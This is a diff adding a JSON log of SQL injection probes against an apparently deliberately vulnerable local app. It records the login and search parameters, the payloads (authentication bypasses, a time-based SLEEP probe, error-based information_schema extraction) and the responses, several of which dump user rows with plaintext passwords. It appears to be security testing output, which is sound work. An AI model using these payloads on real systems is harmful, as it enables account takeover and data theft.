@@ -1,0 +1,257 @@
+[
+  {
+    "request_info": {
+      "target_url": "http://localhost:5000/login",
+      "method": "POST",
+      "injected_parameter": "username",
+      "payload_used": "' OR '1'='1' /*"
+    },
+    "response_info": {
+      "status_code": 200,
+      "response_time_sec": 2.0265,
+      "content_length": 669,
+      "response_snippet": "{\n  \"endpoint\": \"/login\",\n  \"query\": \"SELECT * FROM users WHERE username = '' OR '1'='1' /*' AND password = 'test'\",\n  \"result\": \"[(1, 'admin', 'password123'), (2, 'admin', 'password123'), (3, 'admin', 'password123'), (4, 'admin', 'password123'), (5, 'admin', 'password123'), (6, 'admin', 'password123'), (7, 'admin', 'password123'), (8, 'admin', 'password123'), (9, 'admin', 'password123'), (10, 'admin', 'password123'), (11, 'admin', 'password123'), (12, 'admin', 'password123'), (13, 'admin', 'pas",
+      "error_message": null
+    }
+  },
+  {
+    "request_info": {
+      "target_url": "http://localhost:5000/login",
+      "method": "POST",
+      "injected_parameter": "username",
+      "payload_used": "' OR '1'='1' #"
+    },
+    "response_info": {
+      "status_code": 500,
+      "response_time_sec": 2.0496,
+      "content_length": 178,
+      "response_snippet": "{\n  \"endpoint\": \"/login\",\n  \"error\": \"unrecognized token: \\\"#\\\"\",\n  \"query\": \"SELECT * FROM users WHERE username = '' OR '1'='1' #' AND password = 'test'\",\n  \"status\": \"error\"\n}\n",
+      "error_message": null
+    }
+  },
+  {
+    "request_info": {
+      "target_url": "http://localhost:5000/login",
+      "method": "POST",
+      "injected_parameter": "username",
+      "payload_used": "' OR username IS NOT NULL --"
+    },
+    "response_info": {
+      "status_code": 200,
+      "response_time_sec": 2.0543,
+      "content_length": 682,
+      "response_snippet": "{\n  \"endpoint\": \"/login\",\n  \"query\": \"SELECT * FROM users WHERE username = '' OR username IS NOT NULL --' AND password = 'test'\",\n  \"result\": \"[(1, 'admin', 'password123'), (2, 'admin', 'password123'), (3, 'admin', 'password123'), (4, 'admin', 'password123'), (5, 'admin', 'password123'), (6, 'admin', 'password123'), (7, 'admin', 'password123'), (8, 'admin', 'password123'), (9, 'admin', 'password123'), (10, 'admin', 'password123'), (11, 'admin', 'password123'), (12, 'admin', 'password123'), (13, ",
+      "error_message": null
+    }
+  },
+  {
+    "request_info": {
+      "target_url": "http://localhost:5000/login",
+      "method": "POST",
+      "injected_parameter": "username",
+      "payload_used": "' OR (SELECT COUNT(*) FROM users) > 0 --"
+    },
+    "response_info": {
+      "status_code": 200,
+      "response_time_sec": 2.0614,
+      "content_length": 694,
+      "response_snippet": "{\n  \"endpoint\": \"/login\",\n  \"query\": \"SELECT * FROM users WHERE username = '' OR (SELECT COUNT(*) FROM users) > 0 --' AND password = 'test'\",\n  \"result\": \"[(1, 'admin', 'password123'), (2, 'admin', 'password123'), (3, 'admin', 'password123'), (4, 'admin', 'password123'), (5, 'admin', 'password123'), (6, 'admin', 'password123'), (7, 'admin', 'password123'), (8, 'admin', 'password123'), (9, 'admin', 'password123'), (10, 'admin', 'password123'), (11, 'admin', 'password123'), (12, 'admin', 'password",
+      "error_message": null
+    }
+  },
+  {
+    "request_info": {
+      "target_url": "http://localhost:5000/login",
+      "method": "POST",
+      "injected_parameter": "username",
+      "payload_used": "' AND 'a'='a' --"
+    },
+    "response_info": {
+      "status_code": 200,
+      "response_time_sec": 2.0336,
+      "content_length": 201,
+      "response_snippet": "{\n  \"endpoint\": \"/login\",\n  \"query\": \"SELECT * FROM users WHERE username = '' AND 'a'='a' --' AND password = 'test'\",\n  \"result\": \"[]\",\n  \"status\": \"success\",\n  \"warning\": \"SQL Injection Vulnerable\"\n}\n",
+      "error_message": null
+    }
+  },
+  {
+    "request_info": {
+      "target_url": "http://localhost:5000/login",
+      "method": "POST",
+      "injected_parameter": "username",
+      "payload_used": "' OR '1'='1' AND SLEEP(5) --"
+    },
+    "response_info": {
+      "status_code": 500,
+      "response_time_sec": 2.0561,
+      "content_length": 190,
+      "response_snippet": "{\n  \"endpoint\": \"/login\",\n  \"error\": \"no such function: SLEEP\",\n  \"query\": \"SELECT * FROM users WHERE username = '' OR '1'='1' AND SLEEP(5) --' AND password = 'test'\",\n  \"status\": \"error\"\n}\n",
+      "error_message": null
+    }
+  },
+  {
+    "request_info": {
+      "target_url": "http://localhost:5000/login",
+      "method": "POST",
+      "injected_parameter": "password",
+      "payload_used": "' OR '1'='1' /*"
+    },
+    "response_info": {
+      "status_code": 200,
+      "response_time_sec": 2.0248,
+      "content_length": 669,
+      "response_snippet": "{\n  \"endpoint\": \"/login\",\n  \"query\": \"SELECT * FROM users WHERE username = 'test' AND password = '' OR '1'='1' /*'\",\n  \"result\": \"[(1, 'admin', 'password123'), (2, 'admin', 'password123'), (3, 'admin', 'password123'), (4, 'admin', 'password123'), (5, 'admin', 'password123'), (6, 'admin', 'password123'), (7, 'admin', 'password123'), (8, 'admin', 'password123'), (9, 'admin', 'password123'), (10, 'admin', 'password123'), (11, 'admin', 'password123'), (12, 'admin', 'password123'), (13, 'admin', 'pas",
+      "error_message": null
+    }
+  },
+  {
+    "request_info": {
+      "target_url": "http://localhost:5000/login",
+      "method": "POST",
+      "injected_parameter": "password",
+      "payload_used": "' OR '1'='1' #"
+    },
+    "response_info": {
+      "status_code": 500,
+      "response_time_sec": 2.077,
+      "content_length": 178,
+      "response_snippet": "{\n  \"endpoint\": \"/login\",\n  \"error\": \"unrecognized token: \\\"#\\\"\",\n  \"query\": \"SELECT * FROM users WHERE username = 'test' AND password = '' OR '1'='1' #'\",\n  \"status\": \"error\"\n}\n",
+      "error_message": null
+    }
+  },
+  {
+    "request_info": {
+      "target_url": "http://localhost:5000/login",
+      "method": "POST",
+      "injected_parameter": "password",
+      "payload_used": "' OR username IS NOT NULL --"
+    },
+    "response_info": {
+      "status_code": 200,
+      "response_time_sec": 2.0261,
+      "content_length": 682,
+      "response_snippet": "{\n  \"endpoint\": \"/login\",\n  \"query\": \"SELECT * FROM users WHERE username = 'test' AND password = '' OR username IS NOT NULL --'\",\n  \"result\": \"[(1, 'admin', 'password123'), (2, 'admin', 'password123'), (3, 'admin', 'password123'), (4, 'admin', 'password123'), (5, 'admin', 'password123'), (6, 'admin', 'password123'), (7, 'admin', 'password123'), (8, 'admin', 'password123'), (9, 'admin', 'password123'), (10, 'admin', 'password123'), (11, 'admin', 'password123'), (12, 'admin', 'password123'), (13, ",
+      "error_message": null
+    }
+  },
+  {
+    "request_info": {
+      "target_url": "http://localhost:5000/login",
+      "method": "POST",
+      "injected_parameter": "password",
+      "payload_used": "' OR (SELECT COUNT(*) FROM users) > 0 --"
+    },
+    "response_info": {
+      "status_code": 200,
+      "response_time_sec": 2.0586,
+      "content_length": 694,
+      "response_snippet": "{\n  \"endpoint\": \"/login\",\n  \"query\": \"SELECT * FROM users WHERE username = 'test' AND password = '' OR (SELECT COUNT(*) FROM users) > 0 --'\",\n  \"result\": \"[(1, 'admin', 'password123'), (2, 'admin', 'password123'), (3, 'admin', 'password123'), (4, 'admin', 'password123'), (5, 'admin', 'password123'), (6, 'admin', 'password123'), (7, 'admin', 'password123'), (8, 'admin', 'password123'), (9, 'admin', 'password123'), (10, 'admin', 'password123'), (11, 'admin', 'password123'), (12, 'admin', 'password",
+      "error_message": null
+    }
+  },
+  {
+    "request_info": {
+      "target_url": "http://localhost:5000/login",
+      "method": "POST",
+      "injected_parameter": "password",
+      "payload_used": "' AND 'a'='a' --"
+    },
+    "response_info": {
+      "status_code": 200,
+      "response_time_sec": 2.0698,
+      "content_length": 201,
+      "response_snippet": "{\n  \"endpoint\": \"/login\",\n  \"query\": \"SELECT * FROM users WHERE username = 'test' AND password = '' AND 'a'='a' --'\",\n  \"result\": \"[]\",\n  \"status\": \"success\",\n  \"warning\": \"SQL Injection Vulnerable\"\n}\n",
+      "error_message": null
+    }
+  },
+  {
+    "request_info": {
+      "target_url": "http://localhost:5000/login",
+      "method": "POST",
+      "injected_parameter": "password",
+      "payload_used": "' OR '1'='1' AND SLEEP(5) --"
+    },
+    "response_info": {
+      "status_code": 500,
+      "response_time_sec": 2.0643,
+      "content_length": 190,
+      "response_snippet": "{\n  \"endpoint\": \"/login\",\n  \"error\": \"no such function: SLEEP\",\n  \"query\": \"SELECT * FROM users WHERE username = 'test' AND password = '' OR '1'='1' AND SLEEP(5) --'\",\n  \"status\": \"error\"\n}\n",
+      "error_message": null
+    }
+  },
+  {
+    "request_info": {
+      "target_url": "http://localhost:5000/search",
+      "method": "GET",
+      "injected_parameter": "keyword",
+      "payload_used": "' OR '1'='1' LIMIT 1 -- "
+    },
+    "response_info": {
+      "status_code": 404,
+      "response_time_sec": 2.0405,
+      "content_length": 207,
+      "response_snippet": "<!doctype html>\n<html lang=en>\n<title>404 Not Found</title>\n<h1>Not Found</h1>\n<p>The requested URL was not found on the server. If you entered the URL manually please check your spelling and try again.</p>\n",
+      "error_message": null
+    }
+  },
+  {
+    "request_info": {
+      "target_url": "http://localhost:5000/search",
+      "method": "GET",
+      "injected_parameter": "keyword",
+      "payload_used": "' OR (SELECT COUNT(*) FROM information_schema.tables) > 0 -- "
+    },
+    "response_info": {
+      "status_code": 404,
+      "response_time_sec": 2.0839,
+      "content_length": 207,
+      "response_snippet": "<!doctype html>\n<html lang=en>\n<title>404 Not Found</title>\n<h1>Not Found</h1>\n<p>The requested URL was not found on the server. If you entered the URL manually please check your spelling and try again.</p>\n",
+      "error_message": null
+    }
+  },
+  {
+    "request_info": {
+      "target_url": "http://localhost:5000/search",
+      "method": "GET",
+      "injected_parameter": "keyword",
+      "payload_used": "' AND 'x'='x' -- "
+    },
+    "response_info": {
+      "status_code": 404,
+      "response_time_sec": 2.0626,
+      "content_length": 207,
+      "response_snippet": "<!doctype html>\n<html lang=en>\n<title>404 Not Found</title>\n<h1>Not Found</h1>\n<p>The requested URL was not found on the server. If you entered the URL manually please check your spelling and try again.</p>\n",
+      "error_message": null
+    }
+  },
+  {
+    "request_info": {
+      "target_url": "http://localhost:5000/search",
+      "method": "GET",
+      "injected_parameter": "keyword",
+      "payload_used": "' OR 'a'='a' /* "
+    },
+    "response_info": {
+      "status_code": 404,
+      "response_time_sec": 2.0861,
+      "content_length": 207,
+      "response_snippet": "<!doctype html>\n<html lang=en>\n<title>404 Not Found</title>\n<h1>Not Found</h1>\n<p>The requested URL was not found on the server. If you entered the URL manually please check your spelling and try again.</p>\n",
+      "error_message": null
+    }
+  },
+  {
+    "request_info": {
+      "target_url": "http://localhost:5000/search",
+      "method": "GET",
+      "injected_parameter": "keyword",
+      "payload_used": "' AND (SELECT 1 FROM (SELECT COUNT(*), CONCAT((SELECT user()),0x3a,(SELECT database())) AS x FROM information_schema.tables GROUP BY x) a) b) -- "
+    },
+    "response_info": {
+      "status_code": 404,
+      "response_time_sec": 2.075,
+      "content_length": 207,
+      "response_snippet": "<!doctype html>\n<html lang=en>\n<title>404 Not Found</title>\n<h1>Not Found</h1>\n<p>The requested URL was not found on the server. If you entered the URL manually please check your spelling and try again.</p>\n",
+      "error_message": null
+    }
+  }
+]
